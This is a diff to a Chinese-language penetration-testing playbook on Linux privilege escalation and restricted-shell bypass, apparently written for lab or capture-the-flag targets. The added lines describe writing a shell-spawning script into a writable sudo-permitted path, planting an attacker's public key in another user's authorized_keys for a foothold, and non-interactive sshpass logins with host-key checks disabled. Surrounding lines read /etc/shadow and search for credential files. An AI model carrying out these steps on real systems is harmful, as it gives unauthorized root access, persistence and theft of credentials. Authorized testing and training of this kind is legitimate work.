@@ -46,9 +46,12 @@ strings <BINARY_PATH> | grep -E "system|exec|sh|bash"
 # 1. 非交互式列出当前用户拥有的 sudo 特权 (不触发密码等待)
 sudo -l -n 2>/dev/null
 
-# 2. 若存在 (ALL : ALL) ALL 或特定命令带 NOPASSWD:
-# 检索 GTFOBins 查看对应的 sudo 利用参数
+# 2. 检查被授权目标绝对路径及父目录权限（目标脚本可写，或目标尚不存在但父目录对当前用户可写）
+ls -ld <TARGET_DIR> <TARGET_PATH> 2>/dev/null
 ```
+- **root 直接可写/待建目标路径**：若目标文件可写、或目标文件尚不存在但父目录对当前用户可写，直接写入可执行提权脚本（`#!/bin/sh` + 赋予权限/读目标/弹 shell，`chmod +x`），再以 `sudo <TARGET_PATH>` 触发执行。
+- **非 root 中转用户文件权限滥用**：当 `sudo -l` 显示 `(other_user) NOPASSWD: /bin/cp` 等文件复制/写入命令且本地开放 SSH 时，在 `/tmp` 生成临时密钥对，用该 `sudo -u <other_user>` 权限将公钥写入对方 `~/.ssh/authorized_keys`（并保持 `600` 权限），随后以 `other_user` 登录并**立即重跑 `sudo -l -n` 与 SUID 排查**。
+- **标准二进制作业**：其余系统二进制对照 GTFOBins 查看对应 `sudo` 利用参数。
 
 ### 3. 验证判据 (Oracle)
 - 成功利用 sudo 执行特权操作，回显 `root` 权限内容。
@@ -116,10 +119,11 @@ nc -zv 127.0.0.1 LOCAL_PORT
 
 ### 2. 标准排查作业流 (SOP)
 ```bash
-# 1. SSH 原生指令绕过 rbash (在子进程 shell 启动前由 sshd 执行):
-ssh user@TARGET_IP -t "/bin/bash"
-ssh user@TARGET_IP "cat /etc/shadow"
-scp user@TARGET_IP:/path/to/sensitive/file .
+# 1. 免交互口令/密钥 SSH 直连并绕过 rbash (由 sshd 直接拉起 /bin/bash 或单次执行命令)
+sshpass -p '<PASS>' ssh -o StrictHostKeyChecking=no -p <PORT> <USER>@<TARGET_IP> -t "/bin/bash"
+sshpass -p '<PASS>' ssh -o StrictHostKeyChecking=no -p <PORT> <USER>@<TARGET_IP> "id; sudo -l -n"
+sshpass -p '<PASS>' scp -o StrictHostKeyChecking=no -P <PORT> <USER>@<TARGET_IP>:/path/to/file .
+# 若已写入己方临时公钥至 ~/.ssh/authorized_keys，后续直接 ssh -i <KEY_PATH> 复用会话
 
 # 2. 定向扫描敏感凭据与配置文件
 find / -name ".env" -o -name "*.conf" -o -name "*.ini" -o -name "config*.php" 2>/dev/null
